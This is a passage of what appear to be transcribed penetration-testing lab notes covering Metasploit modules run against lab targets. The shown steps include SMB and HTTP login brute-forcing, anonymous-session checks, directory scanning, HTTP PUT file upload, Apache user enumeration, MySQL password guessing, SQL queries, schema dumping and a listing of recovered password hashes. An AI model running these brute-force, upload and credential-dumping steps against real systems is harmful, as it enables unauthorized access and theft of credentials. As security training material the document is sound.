+   PRESERVE_DOMAINS   true             no        Respect a username that contains a domain name.
+   Proxies                             no        A proxy chain of format type:host:port[,type:host:port][...]
+   RECORD_GUEST       false            no        Record guest-privileged random logins to the database
+   RHOSTS             192.91.46.3     yes       The target address range or CIDR identifier
+   RPORT              445              yes       The SMB service port (TCP)
+   SMBDomain          .                no        The Windows domain to use for authentication
+   SMBPass                             no        The password for the specified username
+   SMBUser                             no        The username to authenticate as
+   STOP_ON_SUCCESS    false            yes       Stop guessing when a credential works for a host
+   THREADS            1                yes       The number of concurrent threads
+   USERPASS_FILE                       no        File containing users and passwords separated by space, one pair per line
+   USER_AS_PASS       false            no        Try the username as the password for all users
+   USER_FILE                           no        File containing usernames, one per line
+   VERBOSE            true             yes       Whether to print output for all attempts
+
+msf5 auxiliary(scanner/smb/smb_login) > set SMBUser admin
+SMBUser => admin
+msf5 auxiliary(scanner/smb/smb_login) > set PASS_FILE /usr/share/metasploit-framework/data/wordlists/unix_passwords.txt
+PASS_FILE => /usr/share/metasploit-framework/data/wordlists/unix_passwords.txt
+msf5 auxiliary(scanner/smb/smb_login) >
+
+
+PAGE 20
+=======
+
+[1] MSF — SMB LOGIN BRUTEFORCE AND LISTING SHARES WITH smbclient
+
+msf5 auxiliary(scanner/smb/smb_login) > run
+
+[*] 192.91.46.3:445      - 192.91.46.3:445 - Starting SMB login bruteforce
+[-] 192.91.46.3:445      - 192.91.46.3:445 - Failed: '.\admin:admin',
+[-] 192.91.46.3:445      - 192.91.46.3:445 - Failed: '.\admin:123456',
+[-] 192.91.46.3:445      - 192.91.46.3:445 - Failed: '.\admin:12345',
+[-] 192.91.46.3:445      - 192.91.46.3:445 - Failed: '.\admin:123456789',
+[+] 192.91.46.3:445      - 192.91.46.3:445 - Success: '.\admin:password'
+[*] 192.91.46.3:445      - Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+msf5 auxiliary(scanner/smb/smb_login) > exit
+root@attackdefense:~# smbclient -L \\\\192.91.46.3\\ -U admin
+Enter WORKGROUP\admin's password:
+
+        Sharename       Type      Comment
+        ---------       ----      -------
+        public          Disk
+        john            Disk
+        aisha           Disk
+        emma            Disk
+        everyone        Disk
+        IPC$            IPC       IPC Service (samba.recon.lab)
+Reconnecting with SMB1 for workgroup listing.
+
+        Server               Comment
+        ---------            -------
+
+        Workgroup            Master
+        ---------            -------
+        RECONLABS            SAMBA-RECON
+
+root@attackdefense:~#
+
+
+[2] CONNECTING TO THE public SHARE WITH smbclient
+
+[*] 192.91.46.3:445      - 192.91.46.3:445 - Starting SMB login bruteforce
+[-] 192.91.46.3:445      - 192.91.46.3:445 - Failed: '.\admin:admin',
+[-] 192.91.46.3:445      - 192.91.46.3:445 - Failed: '.\admin:123456',
+[-] 192.91.46.3:445      - 192.91.46.3:445 - Failed: '.\admin:12345',
+[-] 192.91.46.3:445      - 192.91.46.3:445 - Failed: '.\admin:123456789',
+[+] 192.91.46.3:445      - 192.91.46.3:445 - Success: '.\admin:password'
+[*] 192.91.46.3:445      - Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+msf5 auxiliary(scanner/smb/smb_login) > exit
+root@attackdefense:~# smbclient -L \\\\192.91.46.3\\ -U admin
+Enter WORKGROUP\admin's password:
+
+        Sharename       Type      Comment
+        ---------       ----      -------
+        public          Disk
+        john            Disk
+        aisha           Disk
+        emma            Disk
+        everyone        Disk
+        IPC$            IPC       IPC Service (samba.recon.lab)
+Reconnecting with SMB1 for workgroup listing.
+
+        Server               Comment
+        ---------            -------
+
+        Workgroup            Master
+        ---------            -------
+        RECONLABS            SAMBA-RECON
+
+root@attackdefense:~# smbclient \\\\192.91.46.3\\public -U admin
+Enter WORKGROUP\admin's password:
+Try "help" to get a list of possible commands.
+smb: \>
+
+
+PAGE 21
+=======
+
+[1] CONNECTING TO THE aisha SHARE AND LISTING ITS CONTENTS
+
+root@attackdefense:~# smbclient -L \\\\192.91.46.3\\ -U admin
+Enter WORKGROUP\admin's password:
+
+        Sharename       Type      Comment
+        ---------       ----      -------
+        public          Disk
+        john            Disk
+        aisha           Disk
+        emma            Disk
+        everyone        Disk
+        IPC$            IPC       IPC Service (samba.recon.lab)
+Reconnecting with SMB1 for workgroup listing.
+
+        Server               Comment
+        ---------            -------
+
+        Workgroup            Master
+        ---------            -------
+        RECONLABS            SAMBA-RECON
+
+root@attackdefense:~# smbclient \\\\192.91.46.3\\aisha -U admin
+Enter WORKGROUP\admin's password:
+Try "help" to get a list of possible commands.
+smb: \> ls
+  .                                   D        0  Tue Nov 27 13:36:13 2018
+  ..                                  D        0  Tue Nov 27 13:36:13 2018
+  dir                                 D        0  Tue Nov 27 13:36:13 2018
+
+                1981832052 blocks of size 1024. 216968932 blocks available
+smb: \>
+
+
+PAGE 22
+======
+
+[1] STEP 8 — NETBIOS COMPUTER NAME WITH nmblookup, STEP 9 — NULL SESSION CHECK
+
+Step 8: Find the NetBIOS computer name of samba server using nmblookup.
+
+Command:
+
+  nmblookup -A demo.ine.local
+
+┌──(root㉿INE)-[~]
+└─# nmblookup -A demo.ine.local
+Looking up status of 192.220.69.3
+        SAMBA-RECON     <00> -         H <ACTIVE>
+        SAMBA-RECON     <03> -         H <ACTIVE>
+        SAMBA-RECON     <20> -         H <ACTIVE>
+        ..__MSBROWSE__. <01> - <GROUP> H <ACTIVE>
+        RECONLABS       <00> - <GROUP> H <ACTIVE>
+        RECONLABS       <1d> -         H <ACTIVE>
+        RECONLABS       <1e> - <GROUP> H <ACTIVE>
+
+        MAC Address = 00-00-00-00-00-00
+
+┌──(root㉿INE)-[~]
+└─#
+
+SAMBA-RECON
+
+Step 9: Using smbclient determine whether anonymous connection (null session) is allowed
+on the samba server or not.
+
+Command:
+
+  smbclient -L demo.ine.local -N
+
+Anonymous connection is allowed since shares are displayed without requirement of
+[text cut off at the bottom edge of the screenshot]
+
+
+PAGE 23
+======
+
+[1] STEP 10 — NULL SESSION CHECK WITH rpcclient
+
+Step 10: Using rpcclient determine whether anonymous connection (null session) is allowed
+on the samba server or not.
+
+Command:
+
+  rpcclient -U "" -N demo.ine.local
+
+Anonymous connection is allowed since no errors are thrown while connecting to samba
+server without any credentials.
+
+┌──(root㉿INE)-[~]
+└─# rpcclient -U "" -N demo.ine.local
+rpcclient $>
+
+Allowed.
+
+
+[2] WEB SERVER ENUMERATION
+
+A web server is software that is used to serve website data on the web.
+
+Web servers utilize HTTP (Hypertext Transfer Protocol) to facilitate the
+communication between clients and the web server.
+
+HTTP is an application layer protocol that utilizes TCP port 80 for communication.
+
+We can utilize auxiliary modules to enumerate the web server version, HTTP
+headers, brute-force directories and much more.
+
+Examples of popular web servers are; Apache, Nginx and Microsoft IIS.
+
+
+PAGE 24
+======
+
+[1] MSF — auxiliary/scanner/http/http_header
+
+msf5 auxiliary(scanner/http/http_header) > show options
+
+Module options (auxiliary/scanner/http/http_header):
+
+   Name         Current Setting                                                         Required  Description
+   ----         ---------------                                                         --------  -----------
+   HTTP_METHOD  HEAD                                                                    yes       HTTP Method to use, HEAD or GET (Accepted: GET, HEAD)
+   IGN_HEADER   Vary,Date,Content-Length,Connection,Etag,Expires,Pragma,Accept-Ranges   yes       List of headers to ignore, seperated by comma
+   Proxies                                                                             no        A proxy chain of format type:host:port[,type:host:port][...]
+   RHOSTS       192.140.160.3                                                           yes       The target address range or CIDR identifier
+   RPORT        80                                                                      yes       The target port (TCP)
+   SSL          false                                                                   no        Negotiate SSL/TLS for outgoing connections
+   TARGETURI    /                                                                       yes       The URI to use
+   THREADS      1                                                                       yes       The number of concurrent threads
+   VHOST                                                                               no        HTTP server virtual host
+
+msf5 auxiliary(scanner/http/http_header) > run
+
+[+] 192.140.160.3:80     : CONTENT-TYPE: text/html
+[+] 192.140.160.3:80     : LAST-MODIFIED: Wed, 27 Feb 2019 04:21:01 GMT
+[+] 192.140.160.3:80     : SERVER: Apache/2.4.18 (Ubuntu)
+[+] 192.140.160.3:80     : detected 3 headers
+[*] Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+msf5 auxiliary(scanner/http/http_header) >
+
+
+[2] MSF — auxiliary/scanner/http/dir_scanner
+
+msf5 auxiliary(scanner/http/dir_scanner) > show options
+
+Module options (auxiliary/scanner/http/dir_scanner):
+
+   Name        Current Setting                                                  Required  Description
+   ----        ---------------                                                  --------  -----------
+   DICTIONARY  /usr/share/metasploit-framework/data/wmap/wmap_dirs.txt          no        Path of word dictionary to use
+   PATH        /                                                                yes       The path  to identify files
+   Proxies                                                                      no        A proxy chain of format type:host:port[,type:host:port][...]
+   RHOSTS      192.140.160.3                                                    yes       The target address range or CIDR identifier
+   RPORT       80                                                               yes       The target port (TCP)
+   SSL         false                                                            no        Negotiate SSL/TLS for outgoing connections
+   THREADS     1                                                                yes       The number of concurrent threads
+   VHOST                                                                        no        HTTP server virtual host
+
+msf5 auxiliary(scanner/http/dir_scanner) > run
+
+[*] Detecting error code
+[*] Using code '404' as not found for 192.140.160.3
+[+] Found http://192.140.160.3:80/cgi-bin/ 404 (192.140.160.3)
+[+] Found http://192.140.160.3:80/data/ 404 (192.140.160.3)
+[+] Found http://192.140.160.3:80/downloads/ 404 (192.140.160.3)
+[+] Found http://192.140.160.3:80/doc/ 404 (192.140.160.3)
+[+] Found http://192.140.160.3:80/icons/ 404 (192.140.160.3)
+
+
+PAGE 25
+======
+
+[1] MSF — auxiliary/scanner/http/files_dir
+
+msf5 auxiliary(scanner/http/files_dir) > show options
+
+Module options (auxiliary/scanner/http/files_dir):
+
+   Name        Current Setting                                              Required  Description
+   ----        ---------------                                              --------  -----------
+   DICTIONARY  /usr/share/metasploit-framework/data/wmap/wmap_files.txt     no        Path of word dictionary to use
+   EXT                                                                      no        Append file extension to use
+   PATH        /                                                            yes       The path  to identify files
+   Proxies                                                                  no        A proxy chain of format type:host:port[,type:host:port][...]
+   RHOSTS      192.140.160.3                                                yes       The target address range or CIDR identifier
+   RPORT       80                                                           yes       The target port (TCP)
+   SSL         false                                                        no        Negotiate SSL/TLS for outgoing connections
+   THREADS     1                                                            yes       The number of concurrent threads
+   VHOST                                                                    no        HTTP server virtual host
+
+msf5 auxiliary(scanner/http/files_dir) > set DI
+
+
+[2] MSF — auxiliary/scanner/http/http_login
+
+msf5 auxiliary(scanner/http/http_login) > show options
+
+Module options (auxiliary/scanner/http/http_login):
+
+   Name              Current Setting                                                       Required  Description
+   ----              ---------------                                                       --------  -----------
+   AUTH_URI                                                                                no        The URI to authenticate against (default:auto)
+   BLANK_PASSWORDS   false                                                                 no        Try blank passwords for all users
+   BRUTEFORCE_SPEED  5                                                                     yes       How fast to bruteforce, from 0 to 5
+   DB_ALL_CREDS      false                                                                 no        Try each user/password couple stored in the current database
+   DB_ALL_PASS       false                                                                 no        Add all passwords in the current database to the list
+   DB_ALL_USERS      false                                                                 no        Add all users in the current database to the list
+   PASS_FILE         /usr/share/metasploit-framework/data/wordlists/http_default_pass.txt    no        File containing passwords, one per line
+   Proxies                                                                                 no        A proxy chain of format type:host:port[,type:host:port][...]
+   REQUESTTYPE       GET                                                                   no        Use HTTP-GET or HTTP-PUT for Digest-Auth, PROPFIND for WebDAV (default:GET)
+   RHOSTS            192.140.160.3                                                         yes       The target address range or CIDR identifier
+   RPORT             80                                                                    yes       The target port (TCP)
+   SSL               false                                                                 no        Negotiate SSL/TLS for outgoing connections
+   STOP_ON_SUCCESS   false                                                                 yes       Stop guessing when a credential works for a host
+   THREADS           1                                                                     yes       The number of concurrent threads
+   USERPASS_FILE     /usr/share/metasploit-framework/data/wordlists/http_default_userpass.txt  no     File containing users and passwords separated by space, one pair per line
+   USER_AS_PASS      false                                                                 no        Try the username as the password for all users
+   USER_FILE         /usr/share/metasploit-framework/data/wordlists/http_default_users.txt   no        File containing users, one per line
+   VERBOSE           true                                                                  yes       Whether to print output for all attempts
+   VHOST                                                                                   no        HTTP server virtual host
+
+msf5 auxiliary(scanner/http/http_login) > set AUTH_URI /secure/
+AUTH_URI => /secure/
+msf5 auxiliary(scanner/http/http_login) > unset USERPASS_FILE
+Unsetting USERPASS_FILE...
+msf5 auxiliary(scanner/http/http_login) >
+
+
+PAGE 26
+======
+
+[1] MSF — auxiliary/scanner/http/apache_userdir_enum
+
+msf5 auxiliary(scanner/http/http_login) > search apache_userdir_enum
+
+Matching Modules
+================
+
+ #  Name                                          Disclosure Date  Rank    Check  Description
+ -  ----                                          ---------------  ----    -----  -----------
+ 1  auxiliary/scanner/http/apache_userdir_enum                     normal  Yes    Apache "mod_userdir" User Enumeration
+
+msf5 auxiliary(scanner/http/http_login) > use auxiliary/scanner/http/apache_userdir_enum
+msf5 auxiliary(scanner/http/apache_userdir_enum) > show options
+
+Module options (auxiliary/scanner/http/apache_userdir_enum):
+
+   Name              Current Setting                                             Required  Description
+   ----              ---------------                                             --------  -----------
+   BRUTEFORCE_SPEED  5                                                           yes       How fast to bruteforce, from 0 to 5
+   DB_ALL_CREDS      false                                                       no        Try each user/password couple stored in the current database
+   DB_ALL_PASS       false                                                       no        Add all passwords in the current database to the list
+   DB_ALL_USERS      false                                                       no        Add all users in the current database to the list
+   Proxies                                                                       no        A proxy chain of format type:host:port[,type:host:port][...]
+   RHOSTS            192.140.160.3                                               yes       The target address range or CIDR identifier
+   RPORT             80                                                          yes       The target port (TCP)
+   SSL               false                                                       no        Negotiate SSL/TLS for outgoing connections
+   TARGETURI         /                                                           yes       The path to users Home Page
+   THREADS           1                                                           yes       The number of concurrent threads
+   USERNAME                                                                      no        A specific username to authenticate as
+   USER_FILE         /usr/share/metasploit-framework/data/wordlists/unix_users.txt  yes      File containing users, one per line
+   VERBOSE           true                                                        yes       Whether to print output for all attempts
+   VHOST                                                                         no        HTTP server virtual host
+
+msf5 auxiliary(scanner/http/apache_userdir_enum) >
+
+
+PAGE 27
+======
+
+[1] MODULE 8 — auxiliary/scanner/http/http_put (UPLOADING A FILE)
+
+Module 8: auxiliary/scanner/http/http_put
+
+Commands:
+
+  use auxiliary/scanner/http/http_put
+  set RHOSTS victim-1
+  set PATH /data
+  set FILENAME test.txt
+  set FILEDATA "Welcome To AttackDefense"
+  run
+
+msf6 auxiliary(scanner/http/files_dir) > use auxiliary/scanner/http/http_put
+msf6 auxiliary(scanner/http/http_put) > set RHOSTS victim-1
+RHOSTS => victim-1
+msf6 auxiliary(scanner/http/http_put) > set PATH /data
+PATH => /data
+msf6 auxiliary(scanner/http/http_put) > set FILENAME test.txt
+FILENAME => test.txt
+msf6 auxiliary(scanner/http/http_put) > set FILEDATA "Welcome To AttackDefense"
+FILEDATA => Welcome To AttackDefense
+msf6 auxiliary(scanner/http/http_put) > run
+
+[+] File uploaded: http://192.74.12.3:80/data/test.txt
+[*] Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+msf6 auxiliary(scanner/http/http_put) >
+
+We can observe that we have successfully written a file on the target server. If the file
+already exists it will overwrite it. Let's use wget and download the test.txt file and verify it.
+
+Commands:
+
+  wget http://victim-1:80/data/test.txt
+  cat test.txt
+
+
+PAGE 28
+======
+
+[1] MODULE 9 (http_login) AND MODULE 10 (apache_userdir_enum)
+
+msf6 auxiliary(scanner/http/http_login) > use auxiliary/scanner/http/http_login
+msf6 auxiliary(scanner/http/http_login) > set RHOSTS victim-1
+RHOSTS => victim-1
+msf6 auxiliary(scanner/http/http_login) > set AUTH_URI /secure/
+AUTH_URI => /secure/
+msf6 auxiliary(scanner/http/http_login) > set VERBOSE false
+VERBOSE => false
+msf6 auxiliary(scanner/http/http_login) > run
+
+[*] Attempting to login to http://victim-1:80/secure/ (192.236.2.3)
+[+] 192.236.2.3:80 - Success: 'bob:123321'
+[*] Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+msf6 auxiliary(scanner/http/http_login) >
+
+Module 10: auxiliary/scanner/http/apache_userdir_enum
+
+Commands:
+
+  use auxiliary/scanner/http/apache_userdir_enum
+  set USER_FILE /usr/share/metasploit-framework/data/wordlists/common_users.txt
+  set RHOSTS victim-1
+  set VERBOSE false
+  run
+
+msf6 auxiliary(scanner/http/http_login) > use auxiliary/scanner/http/apache_userdir_enum
+msf6 auxiliary(scanner/http/apache_userdir_enum) > set USER_FILE /usr/share/metasploit-framework/data/wordlists/common_users.txt
+USER_FILE => /usr/share/metasploit-framework/data/wordlists/common_users.txt
+msf6 auxiliary(scanner/http/apache_userdir_enum) > set RHOSTS victim-1
+RHOSTS => victim-1
+msf6 auxiliary(scanner/http/apache_userdir_enum) > set VERBOSE false
+VERBOSE => false
+msf6 auxiliary(scanner/http/apache_userdir_enum) > run
+
+[+] http://192.74.12.3/ - Apache UserDir: 'rooty' found
+[+] http://192.74.12.3/ - Apache UserDir: 'backup' found
+[+] http://192.74.12.3/ - Apache UserDir: 'bin' found
+[+] http://192.74.12.3/ - Apache UserDir: 'daemon' found
+[+] http://192.74.12.3/ - Apache UserDir: 'games' found
+[+] http://192.74.12.3/ - Apache UserDir: 'gnats' found
+[+] http://192.74.12.3/ - Apache UserDir: 'irc' found
+[+] http://192.74.12.3/ - Apache UserDir: 'list' found
+[+] http://192.74.12.3/ - Apache UserDir: 'lp' found
+[+] http://192.74.12.3/ - Apache UserDir: 'mail' found
+[+] http://192.74.12.3/ - Apache UserDir: 'man' found
+[+] http://192.74.12.3/ - Apache UserDir: 'news' found
+[+] http://192.74.12.3/ - Apache UserDir: 'nobody' found
+[+] http://192.74.12.3/ - Apache UserDir: 'proxy' found
+[+] http://192.74.12.3/ - Apache UserDir: 'sync' found
+[+] http://192.74.12.3/ - Apache UserDir: 'sys' found
+[+] http://192.74.12.3/ - Apache UserDir: 'uucp' found
+[+] http://192.74.12.3/ - Users found: backup, bin, daemon, games, gnats, irc, list, lp, mail, man, news, nobody, proxy, rooty, sync, sys, uucp
+[*] Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+msf6 auxiliary(scanner/http/apache_userdir_enum) >
+
+
+PAGE 29
+======
+
+[1] MYSQL ENUMERATION
+
+MySQL is an open-source relational database management system based on SQL
+(Structured Query Language).
+
+It is typically used to store records, customer data, and is most commonly
+deployed to store web application data.
+
+MySQL utilizes TCP port 3306 by default, however, like any service it can be
+hosted on any open TCP port.
+
+We can utilize auxiliary modules to enumerate the version of MySQL, perform
+brute-force attacks to identify passwords, execute SQL queries and much more.
+
+
+[2] MSF — auxiliary/scanner/mysql/mysql_version
+
+msf5 auxiliary(scanner/mysql/mysql_version) > show options
+
+Module options (auxiliary/scanner/mysql/mysql_version):
+
+   Name     Current Setting  Required  Description
+   ----     ---------------  --------  -----------
+   RHOSTS   192.143.6.3      yes       The target address range or CIDR identifier
+   RPORT    3306             yes       The target port (TCP)
+   THREADS  1                yes       The number of concurrent threads
+
+msf5 auxiliary(scanner/mysql/mysql_version) > run
+
+[+] 192.143.6.3:3306      - 192.143.6.3:3306 is running MySQL 5.5.61-0ubuntu0.14.04.1 (protocol 10)
+[*] 192.143.6.3:3306      - Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+msf5 auxiliary(scanner/mysql/mysql_version) > search mysql_login
+
+Matching Modules
+================
+
+ #  Name                              Disclosure Date  Rank    Check  Description
+ -  ----                              ---------------  ----    -----  -----------
+ 1  auxiliary/scanner/mysql/mysql_login                  normal  Yes    MySQL Login Utility
+
+msf5 auxiliary(scanner/mysql/mysql_version) > use auxiliary/scanner/mysql/mysql_login
+msf5 auxiliary(scanner/mysql/mysql_login) >
+
+
+PAGE 30
+======
+
+[1] MSF — RUNNING mysql_login AND SEARCHING FOR mysql_enum
+
+msf5 auxiliary(scanner/mysql/mysql_login) > run
+
+[+] 192.143.6.3:3306      - 192.143.6.3:3306 - Success: 'root:twinkle'
+[*] 192.143.6.3:3306      - Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+msf5 auxiliary(scanner/mysql/mysql_login) > search mysql_enum
+
+Matching Modules
+================
+
+ #  Name                              Disclosure Date  Rank    Check  Description
+ -  ----                              ---------------  ----    -----  -----------
+ 1  auxiliary/admin/mysql/mysql_enum                    normal  No     MySQL Enumeration Module
+
+msf5 auxiliary(scanner/mysql/mysql_login) > use auxiliary/admin/mysql/mysql_enum
+msf5 auxiliary(admin/mysql/mysql_enum) >
+
+
+[2] MSF — mysql_enum USERS AND mysql_sql QUERY EXECUTION
+
+[screenshot starts in the middle of the mysql_enum output]
+
+[*] 192.143.6.3:3306      - User: filetest Host: %
+[*] 192.143.6.3:3306      - User: root Host: %
+[*] Auxiliary module execution completed
+msf5 auxiliary(admin/mysql/mysql_enum) > search mysql_sql
+
+Matching Modules
+================
+
+ #  Name                            Disclosure Date  Rank    Check  Description
+ -  ----                            ---------------  ----    -----  -----------
+ 1  auxiliary/admin/mysql/mysql_sql                  normal  No     MySQL SQL Generic Query
+
+msf5 auxiliary(admin/mysql/mysql_enum) > use auxiliary/admin/mysql/mysql_sql
+msf5 auxiliary(admin/mysql/mysql_sql) > show options
+
+Module options (auxiliary/admin/mysql/mysql_sql):
+
+   Name      Current Setting    Required  Description
+   ----      ---------------    --------  -----------
+   PASSWORD                     no        The password for the specified username
+   RHOSTS    192.143.6.3        yes       The target address range or CIDR identifier
+   RPORT     3306               yes       The target port (TCP)
+   SQL       select version()   yes       The SQL to execute.
+   USERNAME                     no        The username to authenticate as
+
+msf5 auxiliary(admin/mysql/mysql_sql) > set PASSWORD twinkle
+PASSWORD => twinkle
+msf5 auxiliary(admin/mysql/mysql_sql) > set USERNAME root
+USERNAME => root
+msf5 auxiliary(admin/mysql/mysql_sql) > run
+[*] Running module against 192.143.6.3
+
+[*] 192.143.6.3:3306 - Sending statement: 'select version()'...
+[*] 192.143.6.3:3306 -  | 5.5.61-0ubuntu0.14.04.1 |
+[*] Auxiliary module execution completed
+msf5 auxiliary(admin/mysql/mysql_sql) >
+
+
+PAGE 31
+======
+
+[1] MSF — RUNNING SQL QUERIES WITH mysql_sql
+
+msf5 auxiliary(admin/mysql/mysql_sql) > show options
+
+Module options (auxiliary/admin/mysql/mysql_sql):
+
+   Name      Current Setting    Required  Description
+   ----      ---------------    --------  -----------
+   PASSWORD  twinkle            no        The password for the specified username
+   RHOSTS    192.143.6.3        yes       The target address range or CIDR identifier
+   RPORT     3306               yes       The target port (TCP)
+   SQL       select version()   yes       The SQL to execute.
+   USERNAME  root               no        The username to authenticate as
+
+msf5 auxiliary(admin/mysql/mysql_sql) > set SQL show databases;
+SQL => show databases;
+msf5 auxiliary(admin/mysql/mysql_sql) > run
+[*] Running module against 192.143.6.3
+
+[*] 192.143.6.3:3306 - Sending statement: 'show databases;'...
+[*] 192.143.6.3:3306 -  | information_schema |
+[*] 192.143.6.3:3306 -  | mysql |
+[*] 192.143.6.3:3306 -  | performance_schema |
+[*] 192.143.6.3:3306 -  | upload |
+[*] 192.143.6.3:3306 -  | vendors |
+[*] 192.143.6.3:3306 -  | videos |
+[*] 192.143.6.3:3306 -  | warehouse |
+[*] Auxiliary module execution completed
+msf5 auxiliary(admin/mysql/mysql_sql) > set SQL use videos;
+SQL => use videos;
+msf5 auxiliary(admin/mysql/mysql_sql) > run
+[*] Running module against 192.143.6.3
+
+[*] 192.143.6.3:3306 - Sending statement: 'use videos;'...
+[*] Auxiliary module execution completed
+msf5 auxiliary(admin/mysql/mysql_sql) >
+
+
+[2] MSF — auxiliary/scanner/mysql/mysql_schemadump OPTIONS
+
+msf5 auxiliary(scanner/mysql/mysql_schemadump) > show options
+
+Module options (auxiliary/scanner/mysql/mysql_schemadump):
+
+   Name             Current Setting  Required  Description
+   ----             ---------------  --------  -----------
+   DISPLAY_RESULTS  true             yes       Display the Results to the Screen
+   PASSWORD                          no        The password for the specified username
+   RHOSTS           192.143.6.3      yes       The target address range or CIDR identifier
+   RPORT            3306             yes       The target port (TCP)
+   THREADS          1                yes       The number of concurrent threads
+   USERNAME                          no        The username to authenticate as
+
+msf5 auxiliary(scanner/mysql/mysql_schemadump) > set PASSWORD twinkle
+PASSWORD => twinkle
+msf5 auxiliary(scanner/mysql/mysql_schemadump) > set USERNAME root
+USERNAME => root
+
+
+PAGE 32
+======
+
+[1] MSF — DUMPING THE MYSQL SCHEMA
+
+msf5 auxiliary(scanner/mysql/mysql_schemadump) > run
+
+[+] 192.143.6.3:3306 - Schema stored in: /root/.msf4/loot/20211113233527_MySQL_ENUM_192.143.6.3_mysql_schema_403887.txt
+[+] 192.143.6.3:3306 - MySQL Server Schema
+
+Host: 192.143.6.3
+Port: 3306
+
+- DBName: upload
+  Tables: []
+
+- DBName: vendors
+  Tables: []
+
+- DBName: videos
+  Tables: []
+
+- DBName: warehouse
+  Tables: []
+
+[*] 192.143.6.3:3306 - Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+msf5 auxiliary(scanner/mysql/mysql_schemadump) >
+
+
+[2] MSF — hosts, services, loot AND creds FOR THE MYSQL TARGET
+
+[screenshot begins at the hosts table; the command line above it is not visible]
+
+Hosts
+=====
+
+address      mac  name  os_name  os_flavor  os_sp  purpose  info  comments
+-------      ---  ----  -------  ---------  -----  -------  ----  --------
+192.143.6.3                Unknown                             device
+
+msf5 auxiliary(scanner/mysql/mysql_schemadump) > services
+
+Services
+========
+
+host         port  proto  name   state  info
+----         ----  -----  ----   -----  ----
+192.143.6.3  3306  tcp    mysql  open   5.5.61-0ubuntu0.14.04.1
+
+msf5 auxiliary(scanner/mysql/mysql_schemadump) > loot
+
+Loot
+====
+
+host         service  type          name                          content     info          path
+----         -------  ----          ----                          -------     ----          ----
+192.143.6.3  mysql    mysql_schema  192.143.6.3_mysql_schema.txt  text/plain  MySQL Schema  /root/.msf4/loot/20211113233527_MySQL_ENUM_192.143.6.3_mysql_schema_403887.txt
+
+msf5 auxiliary(scanner/mysql/mysql_schemadump) > creds
+
+Credentials
+===========
+
+host         origin       service        public            private                                                           realm  private_type         JtR Format
+----         ------       -------        ------            -------                                                           -----  ------------         ----------
+192.143.6.3  192.143.6.3  3306/tcp (mysql)  root                                                                                     Blank password
+192.143.6.3  192.143.6.3  3306/tcp (mysql)  root              *A0E23B565BACCE3E70D223915ABF2554B2540144                                Nonreplayable hash   mysql,mysql-sha1
+192.143.6.3  192.143.6.3  3306/tcp (mysql)  root              twinkle                                                                   Password
+192.143.6.3  192.143.6.3  3306/tcp (mysql)  debian-sys-maint  *F4E71A0BE028B3688230B992EEAC70BC598FA723                                Nonreplayable hash   mysql,mysql-sha1
+192.143.6.3  192.143.6.3  3306/tcp (mysql)  filetest          *81F5E21E35407D884A6CD4A731AEBFB6AF209E1B                                Nonreplayable hash   mysql,mysql-sha1
+192.143.6.3  192.143.6.3  3306/tcp (mysql)  ultra             *94BDCEBE19083CE2A1F959FD02F964C7AF4CFC29                                Nonreplayable hash   mysql,mysql-sha1
+
+
+PAGE 33
+======
+
+[1] MSF — FULL CREDS LIST, THEN CONNECTING WITH THE mysql CLIENT
+
+[screenshot continues the creds table]
+
+192.143.6.3  192.143.6.3  3306/tcp (mysql)  guest             *17FD2DDCC01E0E66405FB1BA16F033188D18F646                                Nonreplayable hash   mysql,mysql-sha1
+192.143.6.3  192.143.6.3  3306/tcp (mysql)  gopher            *027ADC92DD1A83351C64ABCD8BD4BA16EEDA0AB0                                Nonreplayable hash   mysql,mysql-sha1
+192.143.6.3  192.143.6.3  3306/tcp (mysql)  backup            *E6DEAD2645D88071D28F004A209691AC60A72AC9                                Nonreplayable hash   mysql,mysql-sha1
+192.143.6.3  192.143.6.3  3306/tcp (mysql)  sysadmin          *78A1258090DAA81738418E11B73EB494596DFDD3                                Nonreplayable hash   mysql,mysql-sha1
+
+msf5 auxiliary(scanner/mysql/mysql_schemadump) > exit
+root@attackdefense:~# mysql 192.143.6.3 -u root -p
+Enter password:
+ERROR 2002 (HY000): Can't connect to local MySQL server through socket '/var/run/mysqld/mysqld.sock' (2)
+root@attackdefense:~# mysql -h 192.143.6.3 -u root -p
+Enter password:
+Welcome to the MariaDB monitor.  Commands end with ; or \g.
+Your MySQL connection id is 1012
+Server version: 5.5.61-0ubuntu0.14.04.1 (Ubuntu)
+
+Copyright (c) 2000, 2018, Oracle, MariaDB Corporation Ab and others.
+
+Type 'help;' or '\h' for help. Type '\c' to clear the current input statement.
+
+MySQL [(none)]>
+
+
+PAGE 34
+======
+
+[1] STEP 5 — mysql_login, STEP 6 — mysql_enum
+
+Step 5:: Run the auxiliary/scanner/mysql/mysql_login module.
+
+Commands:
+
+  use auxiliary/scanner/mysql/mysql_login
+  set RHOSTS demo.ine.local
+  set USERNAME root
+  set PASS_FILE /usr/share/metasploit-framework/data/wordlists/unix_passwords.txt
+  set VERBOSE false
+  run
+
+msf6 auxiliary(scanner/mysql/mysql_version) >
+msf6 auxiliary(scanner/mysql/mysql_version) > use auxiliary/scanner/mysql/mysql_login
+[*] New in Metasploit 6.4 - The CreateSession option within this module can open an interactive session
+msf6 auxiliary(scanner/mysql/mysql_login) > set RHOSTS demo.ine.local
+RHOSTS => demo.ine.local
+msf6 auxiliary(scanner/mysql/mysql_login) > set USERNAME root
+USERNAME => root
+msf6 auxiliary(scanner/mysql/mysql_login) > set PASS_FILE /usr/share/metasploit-framework/data/wordlists/unix_passwords.txt
+PASS_FILE => /usr/share/metasploit-framework/data/wordlists/unix_passwords.txt
+msf6 auxiliary(scanner/mysql/mysql_login) > set VERBOSE false
+VERBOSE => false
+msf6 auxiliary(scanner/mysql/mysql_login) > run
+
+[+] 192.89.45.3:3306      - 192.89.45.3:3306 - Success: 'root:twinkle'
+[*] demo.ine.local:3306  - Scanned 1 of 1 hosts (100% complete)
+[*] demo.ine.local:3306  - Bruteforce completed, 1 credential was successful.
